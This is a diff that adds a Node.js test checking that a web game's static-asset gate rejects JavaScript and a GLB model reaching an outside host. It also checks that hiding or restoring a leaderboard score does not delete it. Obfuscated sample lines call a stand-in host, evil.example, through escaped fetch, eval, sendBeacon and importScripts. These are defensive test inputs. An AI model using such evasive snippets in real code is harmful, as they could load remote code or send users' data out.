@@ -1358,3 +1358,38 @@ test('§105 server parity: aliased URL href/dynamic code refused, function() all
   const ctx = await startApp(t, { staticDir: makeBundle(t, { extraFiles: { 'js/extra.js': "const f = function() { return 1; };\n" } }) });
   assert.equal((await fetch(ctx.base + '/index.html')).status, 200, 'ordinary function() stays allowed');
 });
+
+test('§106 server gate applies full patterns to normalised JS; GLB uri and hide-pin', async t => {
+  for (const src of [
+    "fetch('\\u0068ttps://evil.example/x');",
+    "\\u0065val('1');",
+    "new \\u0046unction('return 1')();",
+    "el['src']='https://evil.example/x.png';",
+    "navigator['sendBeacon']('https://evil.example/');",
+    "cache.add('https://evil.example/x');",
+    "importScripts('https://evil.example/x.js');",
+  ]) {
+    const ctx = await startApp(t, { staticDir: makeBundle(t, { extraFiles: { 'js/extra.js': src } }) });
+    assert.equal(ctx.app.staticReady, false, src);
+  }
+  const j = Buffer.from(JSON.stringify({ buffers: [{ uri: 'https://evil.example/b.bin' }] }));
+  const pad = (4 - (j.length % 4)) % 4; const head = Buffer.alloc(20);
+  head.write('glTF', 0, 'ascii'); head.writeUInt32LE(2, 4); head.writeUInt32LE(20 + j.length + pad, 8);
+  head.writeUInt32LE(j.length + pad, 12); head.write('JSON', 16, 'ascii');
+  const glbCtx = await startApp(t, { staticDir: makeBundle(t, { extraFiles: { 'assets/evil.glb': Buffer.concat([head, j, Buffer.alloc(pad, 0x20)]) } }) });
+  assert.equal(glbCtx.app.staticReady, false, 'external GLB uri must not verify');
+  // Hide/restore pin: target survives retention and the audited result is real.
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'elah-hide-pin-'));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  const store = new LeaderboardStore(dir);
+  store.data.scores = [
+    ...Array.from({ length: 130 }, (_, i) => ({ id: 'top' + i, name: 'T', hero: 'david', level: 1, kills: 50, time: 18, date: '2026-12-23', hidden: true })),
+    { id: 'target', name: 'Low', hero: 'david', level: 1, kills: 0, time: 7200, date: '2026-12-23' },
+  ];
+  const hidden = store.setScoreHidden('target', true);
+  assert.equal(hidden.hidden, true);
+  assert.ok(store.getScore('target'), 'hide must not silently delete its target');
+  const restored = store.setScoreHidden('target', false);
+  assert.equal(restored.hidden, false);
+  assert.ok(store.getScore('target'), 'restore must not silently delete its target');
+});
